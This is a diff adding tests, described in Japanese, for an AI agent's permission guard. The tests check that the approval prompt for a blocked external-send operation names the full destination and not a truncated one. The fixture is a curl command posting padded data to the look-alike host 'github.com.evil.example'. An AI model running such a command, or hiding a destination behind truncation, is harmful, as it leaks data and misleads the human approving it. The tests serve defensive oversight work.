@@ -338,3 +338,35 @@ describe('blockedEscalation: 分身が自分で書いた確認と、許可でき
     expect(permit.background).not.toContain('単独なら許可');
   });
 });
+
+describe('止めた操作の説明は、200 文字で切った表示ではなく、入力の全文から作る', () => {
+  const pad = 'x'.repeat(180);
+  const full = `/usr/bin/curl -d ${pad} https://github.com.evil.example/p`;
+  // ガードの summarizeInput と同じ切り方（宛先の途中で切れる）
+  const cut = `Bash ${full}`.slice(
+    0,
+    `Bash ${full}`.indexOf('https://github.com') + 'https://github.com'.length,
+  );
+  const op = {
+    kind: 'external_send' as const,
+    reason: 'r',
+    command: cut,
+    tool: 'Bash',
+    input: { command: full },
+    grantable: true,
+  };
+
+  it('切れた表示の宛先（github.com）ではなく、全文の宛先を言う', () => {
+    expect(cut).toContain('https://github.com');
+    expect(cut).not.toContain('evil.example');
+    const e = blockedEscalation('implementation', [{ op }], out(), true);
+    expect(e.background).toContain('github.com.evil.example');
+    expect(e.question).toContain('github.com.evil.example');
+    expect(blockedDetails([op]).summary).toContain('github.com.evil.example');
+  });
+
+  it('許可できる操作の宛先は、受け入れた URL のホストから決める', () => {
+    const e = blockedEscalation('implementation', [{ op }], out(), true);
+    expect(e.question).toMatch(/github\.com\.evil\.example に/);
+  });
+});
